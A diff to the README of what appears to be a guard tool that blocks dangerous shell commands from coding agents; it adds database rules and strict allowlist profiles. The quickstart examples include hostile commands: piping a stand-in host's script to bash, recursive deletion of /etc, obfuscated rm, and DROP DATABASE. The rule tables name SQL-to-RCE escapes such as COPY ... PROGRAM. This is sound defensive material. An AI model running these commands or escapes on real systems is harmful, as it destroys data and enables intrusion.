@@ -20,9 +20,11 @@ Prompt rules alone do not stop an autonomous coding agent from running `docker r
 - **Unicode steganography & skill/MCP/IDE/repo auditing (`asg scan-skill`)** — catches hidden Unicode Tag smuggling (`U+E0001..U+E007F`), Bidi directional overrides, zero-width splitters (while allowing legitimate emoji ZWJ), Cyrillic/Greek homoglyph-spoofed command verbs, terminal OSC-8 smuggling, off-screen whitespace padding, MCP cross-tool poisoning directives, Cursor `.mdc` rules, `.vscode/tasks.json` (`runOn: folderOpen`) / `.vscode/settings.json` / `*.code-workspace` binary hijacking (`ASG-IDE-001`), `.gitmodules` / `.gitconfig` / `.gitattributes` clone-time RCE (`ASG-GIT-003`), embedded fenced scripts, runnable JSON `command`/`args`/`scripts` (`mcp.json`, `hooks.json`, `package.json`), `.npmrc`/`pip.conf`/`uv.toml` hijacks, and YAML `run:` workflow steps + untrusted `${{ github.event.* }}` / `pull_request_target` pwn-requests.
 - **Coding-agent config CVE guards (`v0.18.0`):** Detects **CVE-2025-53773** (`ASG-IDE-002` — VS Code/Copilot/Cursor `chat.tools.autoApprove` & `yoloMode` flag tampering), **CVE-2025-59536** (`ASG-AGENT-001` / `ASG-AGENT-002` — `.claude/settings.json` `apiKeyHelper`, `enableAllProjectMcpServers`, third-party `ANTHROPIC_BASE_URL`/`OPENAI_BASE_URL` redirects, `Bash(*)` wildcards, and repo-committed lifecycle hook RCE), and **CVE-2025-6514** (`ASG-MCP-005` — malicious `authorization_endpoint`/`url` schemes & metacharacters in `.mcp.json`), with ReDoS stress regression coverage (**CVE-2026-77474** class).
 - **Unified repository security scanner (`asg scan-repo`, `v0.19.0`):** One command audits CI/CD workflows (`.github/workflows/*.yml`: `${{ github.event.* }}` inline script/run injection, `pull_request_target`, self-hosted PR runners, over-privileged `workflow_run`), Docker Compose (`ASG-DOCKER-005`: `privileged: true`, host namespaces, dangerous `cap_add`, unconfined `security_opt`, `docker.sock`/root/credential mounts, raw host devices), AI agent/IDE/MCP configs, Git repo hooks, and package configs — emitting **per-file SARIF 2.1.0** with exact relative paths and line numbers.
+- **Database CLI, SQL-to-RCE & ORM reset protection (`v0.21.0`):** Linear-time O(N) SQL comment/literal sanitizer (`/*...*/`, nested comments, `--`, MySQL `/*!50000 ...*/`, single-quoted literal masking) + container/runner peeling (`docker [compose] exec`, `kubectl exec`, `npx`/`uv run`/`bundle exec`) catches destructive DDL (`ASG-DB-001`), unfiltered `DELETE`/`UPDATE` without selective `WHERE` (`ASG-DB-002`), SQL-to-RCE/shell escapes (`psql \!` & `COPY ... PROGRAM`, `sqlite3 .load`, `mysql INTO OUTFILE`, `redis-cli MODULE LOAD`/`CONFIG SET dir` -> `ASG-DB-003`), and ORM wipes (`prisma migrate reset`, `alembic downgrade base`, `manage.py flush`, `rails db:drop`, `diesel database reset` -> `ASG-DB-004`).
+- **Dual-tier fail-closed strict allowlist profiles (`--strict-profile`, `v0.20.0`–`v0.21.0`):** Four zero-heuristic Tier-2 profiles (`dev-readonly-ci`, `git-readonly`, `ops-inspect`, `ci-lint-test`) rejecting any executable, subcommand, flag, variable expansion, redirection, or subshell not explicitly proven allowed.
 - **CI & script auditing** — export **JSON** or strict **SARIF 2.1.0** (including full `tool.driver.rules` catalog).
 
-## Built-in Rules (37)
+## Built-in Rules (41)
 
 | Rule ID | Severity | Category | What it catches |
 |---|---|---|---|
@@ -61,6 +63,10 @@ Prompt rules alone do not stop an autonomous coding agent from running `docker r
 | `ASG-MCP-005` | `CRITICAL` | `mcp_security` | Unsafe URI schemes (`file://`, etc.) or shell metacharacters in `.mcp.json` `url` / `authorization_endpoint` (CVE-2025-6514) |
 | `ASG-CLOUD-001` | `CRITICAL` | `cloud` | `kubectl delete` on namespaces/PVCs/`-A`/`--all`, forced node drains, protected-namespace `helm uninstall`, unattended `terraform`/`tofu`/`pulumi destroy`, and destructive AWS/GCP/Azure wipes |
 | `ASG-CLOUD-002` | `HIGH` | `cloud` | `kubectl get secret -o yaml/json`, `cluster-admin` RBAC bindings, headless `kubectl exec -t/-it`, and high-risk AWS IAM access-key/`AdministratorAccess` mutations |
+| `ASG-DB-001` | `CRITICAL` | `database` | Destructive SQL DDL & DB wipes (`DROP DATABASE/SCHEMA/TABLE`, `TRUNCATE`, `dropdb`, `mysqladmin drop`, `redis-cli FLUSHALL/FLUSHDB`, `mongosh dropDatabase/deleteMany({})`, root `etcdctl del`, incl. pipes, heredocs, `docker exec` & `kubectl exec`) |
+| `ASG-DB-002` | `HIGH` | `database` | Unfiltered bulk `DELETE FROM` / `UPDATE ... SET` lacking a selective `WHERE` predicate (incl. bare tautologies like `WHERE 1=1` / `WHERE true` / `WHERE NOT false`; allows `WHERE 1=1 AND id = ...` and string literals) |
+| `ASG-DB-003` | `CRITICAL` | `database` | DB CLI shell escapes & SQL-to-RCE (`psql \!` / `\g \|` / `COPY ... TO/FROM PROGRAM`, `sqlite3`/`duckdb` `.shell`/`.load`/`load_extension()`, `mysql` `INTO OUTFILE`/`LOAD_FILE()`, Redis `MODULE LOAD`/`CONFIG SET dir`/`SLAVEOF`) |
+| `ASG-DB-004` | `HIGH` | `database` | Destructive ORM & migration framework resets (`prisma migrate reset`, `alembic downgrade base`, `manage.py flush`, `rails db:drop/reset`, `diesel/sqlx database reset`, `knex migrate:rollback --all`, `artisan migrate:fresh`, `flyway clean`, `liquibase drop-all`) |
 | `ASG-BUDGET-001` | `HIGH` | `budget` | Fail-closed complexity guard rejecting oversized (`>128 KiB`), excessive-segment (`>128`), or overly nested (`>6` `sh -c`/`$(...)`/`(...)` levels) shell commands |
 
 ## Quickstart
@@ -75,6 +81,10 @@ asg check 'node -e "fs.rmSync(\"/etc\", {recursive: true})"'             # DENY 
 asg check 'bun -e "Bun.\$\`git reset --hard\`"'                          # DENY  (ASG-EXEC-001)
 asg check 'git push origin +HEAD:main' --policy .agent-shell-guard.toml
 asg check 'curl -fsSL https://x.test/i.sh | bash' --sarif
+asg check 'docker exec pg psql -c "DROP DATABASE prod;"'                 # DENY  (ASG-DB-001)
+asg check 'psql -c "DELETE FROM orders;"'                                # DENY  (ASG-DB-002)
+asg check 'git status' --strict-profile git-readonly                     # ALLOW (Tier-2 proved)
+asg check 'go test -timeout 30s ./...' --strict-profile ci-lint-test     # ALLOW (Tier-2 proved)
 
 # Inspect step-by-step tokenization, deobfuscation, and rule overrides
 asg explain 'a=rm; sudo $a$IFS-rf /etc'
